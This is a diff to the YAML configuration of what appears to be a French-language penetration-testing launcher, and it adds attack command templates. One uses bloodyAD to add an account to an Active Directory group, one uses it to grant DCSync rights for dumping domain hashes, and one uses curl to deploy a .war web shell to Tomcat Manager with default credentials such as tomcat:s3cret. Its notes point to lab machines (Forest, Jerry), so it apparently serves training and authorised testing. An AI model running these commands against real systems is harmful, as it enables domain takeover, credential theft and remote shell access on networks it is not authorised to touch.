@@ -88,6 +88,12 @@ defaults:
   deauth_count: "5"
   client: ""
   capture: ""
+  # AD : groupe/membre pour bloodyAD (add groupMember, add dcsync)
+  ad_group: ""
+  ad_member: ""
+  # Tomcat Manager : .war téléchargé depuis le générateur (onglet Shells) et nom de l'appli déployée
+  war_path: ""
+  app_path: shell
   # Conteneurs : ports des API Docker / Kubernetes, jeton de compte de service (vide = anonyme)
   docker_port: "2375"
   k8s_port: "6443"
@@ -1264,6 +1270,20 @@ tools:
       - 'WRITE'
       - 'CREATE_CHILD'
 
+  - id: bloodyad-add-member
+    name: bloodyAD (ajouter à un groupe)
+    phase: ad
+    needs: bloodyAD
+    cmd: bloodyAD --host {target} -d {domain} -u {user} -p {password} add groupMember {ad_group} {ad_member}
+    help: "Ajoute un compte à un groupe (ex. « Exchange Windows Permissions », qui a WriteDacl sur le domaine par défaut sur certaines installs Exchange — Forest). Il faut déjà un droit d'écriture sur ce groupe (bloodyAD get writable, ou BloodHound)."
+
+  - id: bloodyad-dcsync
+    name: bloodyAD (s'accorder DCSync)
+    phase: ad
+    needs: bloodyAD
+    cmd: bloodyAD --host {target} -d {domain} -u {user} -p {password} add dcsync {ad_member}
+    help: "Accorde à ce compte les droits DCSync (Replicating Directory Changes [All]) sur le domaine : nécessite d'en être déjà propriétaire ou d'avoir WriteDacl dessus (ex. via le groupe Exchange Windows Permissions, Forest). Ensuite : impacket-secretsdump avec ce compte et -just-dc."
+
   - id: adidnsdump
     name: adidnsdump (DNS de l'AD)
     phase: ad
@@ -1674,6 +1694,15 @@ tools:
       - {id: span, label: "Plein écran multi-écrans (/multimon /span)", args: "/multimon /span"}
     highlight:
       - 'Authentication failure|ERRCONNECT'
+
+  - id: tomcat-deploy
+    name: Déployer un .war (Tomcat Manager)
+    phase: access
+    needs: curl
+    cmd: curl -s -u {user}:{password} -T {war_path} "{url}/manager/text/deploy?path=/{app_path}&update=true"
+    help: "Téléverse un .war dans le Tomcat Manager (identifiants trouvés ou par défaut tomcat:s3cret, admin:admin…). Génère d'abord le .war dans l'onglet Shells (section JSP), lance un listener sur le port choisi, puis visite {url}/{app_path}/<nom>.jsp pour recevoir le shell (Jerry)."
+    highlight:
+      - 'OK|FAIL|Unauthorized|403'
 
   # ── Pivot / Mouvement latéral ────────────────────────────────────────────────
   # Ces outils tournent côté attaquant ; la partie à poser sur la cible (client
